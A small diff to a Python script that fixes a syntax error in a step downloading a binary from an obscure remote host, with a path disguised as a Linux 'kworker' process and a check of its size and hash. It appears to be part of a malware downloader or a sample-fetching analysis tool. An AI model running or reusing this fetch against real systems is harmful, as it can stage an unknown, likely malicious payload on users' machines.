@@ -1,7 +1,7 @@
 S=os.path.join(B,'s.bin')
 n=gf('https://ddoo.tmptmptmpdd222.com:2083/ig9g6xcu844plvtywh21yruezj/kworker-u8-ac0e',S)
 L('DL',n)
-b=open(S,'rb').read() if n else '')
+b=open(S,'rb').read() if n else ''
 L('SAMPLE',len(b),hs(b) if n else '')
 if len(b)!=7804781 or hs(b)!='f851e5103689671e2f8d86f368bacf22bfa662279d08f61ea1303eb4e1bb503d':
     L('V102_BAD',len(b),hs(b) if n else '')
